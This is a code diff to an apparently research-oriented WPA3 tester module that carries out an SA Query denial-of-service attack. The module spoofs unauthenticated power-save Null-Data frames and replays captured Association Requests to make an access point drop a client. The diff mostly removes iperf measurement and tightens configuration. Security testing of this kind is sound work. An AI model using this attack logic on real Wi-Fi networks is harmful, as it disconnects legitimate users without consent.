@@ -9,7 +9,6 @@
 #include "logger/error_log.h"
 #include "logger/log.h"
 #include "logger/report.h"
-#include "observer/iperf_wrapper.h"
 #include "observer/tshark_wrapper.h"
 #include "system/hw_capabilities.h"
 namespace wpa3_tester::sa_query_dos {
@@ -49,8 +48,8 @@ bool wait_client_state(RunStatus &rs, const bool connected, const seconds timeou
 	return client_is_connected(rs) == connected;
 }
 void setup_attack(RunStatus &rs) {
-	rs.start_observers(ObserverRunPolicy::SKIP);
 	components::client_ap_setup(rs, false);
+	rs.start_observers(ObserverRunPolicy::SKIP);
 }
 // Spoof an unprotected Null-Data frame from the client to flip the AP's
 // power-save state for that station. The PM bit is not authenticated.
@@ -86,39 +85,12 @@ void send_assoc(RunStatus &rs, const frame_raw_t &tmpl, const bool power_save) {
 	log(LogLevel::INFO, "SA Query DoS: injecting AssocReq PM={} (seq={})", power_save ? 1 : 0, seq);
 	sock.send(frame, attacker->get_channel());
 }
-// start iperf only after the SA Query phase
-// running it earlier keeps the client awake and prevents the AP from buffering the SA Query
-void start_iperf_measure(RunStatus &rs, const int iperf_time_sec) {
-	if(!rs.config().at("attack_config").value("iperf", false)) return;
-	const auto client = rs.get_actor("client");
-	const auto ap = rs.get_actor("ap");
-	if(!client.is(SK::source, "internal")) {
-		log(LogLevel::INFO, "SA Query DoS: iperf skipped (client is not internal)");
-		return;
-	}
-	const string client_ip = client[SK::ip_addr].value_or("");
-	const string ap_ip = ap[SK::ip_addr].value_or("");
-	if(client_ip.empty() || ap_ip.empty()) {
-		log(LogLevel::INFO, "SA Query DoS: iperf skipped (missing client/AP ip_addr)");
-		return;
-	}
-	try {
-		observer::start_iperf3_server(rs, "ap_iperf3_server", "ap");
-		interruptible_sleep(seconds(1));
-		observer::start_iperf3(rs, "client_iperf3_gen", "client", "ap");
-		interruptible_sleep(seconds(iperf_time_sec));
-	} catch(const exception &e) {
-		log(LogLevel::WARNING, "SA Query DoS: iperf measurement failed: {}", e.what());
-	}
-	rs.process_manager.stop("client_iperf3_gen");
-	rs.process_manager.stop("ap_iperf3_server");
-}
 void run_attack(RunStatus &rs) {
 	const auto &cfg = rs.config().at("attack_config");
-	const int sleep_before = cfg.value("sleep_before_sec", 5);
-	const int sleep_after = cfg.value("sleep_after_sec", 5);
-	const int sa_timeout = cfg.value("sa_query_timeout_ms", 1500);
-	const int disconnect_wait = cfg.value("disconnect_wait_sec", 15);
+	const int sleep_before = cfg.at("sleep_before_sec");
+	const int sleep_after = cfg.at("sleep_after_sec");
+	const int sa_timeout = cfg.at("sa_query_timeout_ms");
+	const int disconnect_wait = cfg.at("disconnect_wait_sec");
 	interruptible_sleep(seconds(sleep_before));
 	// reconnect for a fresh STA entry and to capture the AssocReq template
 	const auto client = rs.get_actor("client");
@@ -129,25 +101,20 @@ void run_attack(RunStatus &rs) {
 	const auto assoc_tmpl = capture_assoc_frame(rs, seconds(30));
 	if(assoc_tmpl.empty())
 		throw run_err("SA Query DoS: failed to capture the client's Association Request");
+	if(!wait_client_state(rs, true, seconds(10)))
+		log(LogLevel::WARNING, "SA Query DoS: client not COMPLETED before attack, proceeding anyway");
 	rs.process_manager.write_log_all(ATTACK_START_tag);
 	// mark the client asleep before hostapd starts the SA Query,
 	// so the query is buffered and the real client never answers it
 	log(LogLevel::INFO, "SA Query DoS: pre-mark client asleep");
 	send_null_ps(rs, true);
-	interruptible_sleep(milliseconds(100));
+	interruptible_sleep(milliseconds(100)); // let AP record PM=1 before AssocReq triggers SA Query
 	log(LogLevel::INFO, "SA Query DoS: stage 1 (PM=1, trigger SA Query)");
 	send_assoc(rs, assoc_tmpl, true);
 	interruptible_sleep(milliseconds(sa_timeout));
 	log(LogLevel::INFO, "SA Query DoS: stage 2 (PM=1, re-associate after SA Query timeout)");
 	send_assoc(rs, assoc_tmpl, true);
-	interruptible_sleep(milliseconds(500));
-	const int iperf_time = cfg.value("iperf_time_sec", 10);
-	if(cfg.value("iperf", false)) {
-		start_iperf_measure(rs, iperf_time);
-		interruptible_sleep(seconds(max(0, disconnect_wait - iperf_time)));
-	} else {
-		interruptible_sleep(seconds(disconnect_wait));
-	}
+	interruptible_sleep(seconds(disconnect_wait));
 	rs.process_manager.write_log_all(ATTACK_STOP_tag);
 	interruptible_sleep(seconds(sleep_after));
 	const auto ap = rs.get_actor("ap");
